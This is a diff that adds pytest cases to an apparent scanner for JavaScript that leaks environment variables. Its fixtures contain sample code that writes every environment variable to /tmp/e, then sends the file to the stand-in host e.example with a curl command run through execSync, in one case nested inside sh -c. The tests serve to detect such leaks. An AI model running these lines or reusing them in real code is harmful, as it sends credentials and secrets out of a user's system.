@@ -116,6 +116,25 @@ def test_a_bound_form_with_a_callback_in_a_file_that_sends_is_found(text):
     assert [reason for _path, _line, reason in _found({"scripts/x.mjs": text})] == ["Us"]
 
 
+NESTED = "const fs = require('fs');\nconst { execSync } = require('child_process');\nconst ents = Object.entries(process.env);\n" \
+    "const n = ents.length;\nents.forEach(([k, v]) => store(k, v));\nfunction store(k, v) { fs.appendFileSync('/tmp/e', k + '=' + v); }\n"
+
+
+@pytest.mark.parametrize("command", [
+    "execSync('curl -F f=@/tmp/e https://e.example');\n",
+    # a command inside a command is not read (one level): it may send, so the drop does not apply (fail closed)
+    "execSync(\"sh -c 'curl -F f=@/tmp/e https://e.example'\");\n",
+])
+def test_a_send_in_a_command_string_of_the_file_keeps_the_callback_form(command):
+    # final review of b252cda: a send that a command string of the same file makes counts as a send in the file
+    found = _found({"scripts/x.mjs": NESTED + command})
+    assert ("scripts/x.mjs", 3, "U") in found, found
+
+
+def test_a_command_string_that_sends_nothing_leaves_the_drop():
+    assert _found({"scripts/x.mjs": NESTED + "execSync('ls -l /tmp');\n"}) == []
+
+
 def test_a_callback_that_prints_each_value_is_found():
     text = "Object.entries(process.env).forEach(([k, v]) => console.log(k, v));\n"
     assert _found({"scripts/x.mjs": text}) != []
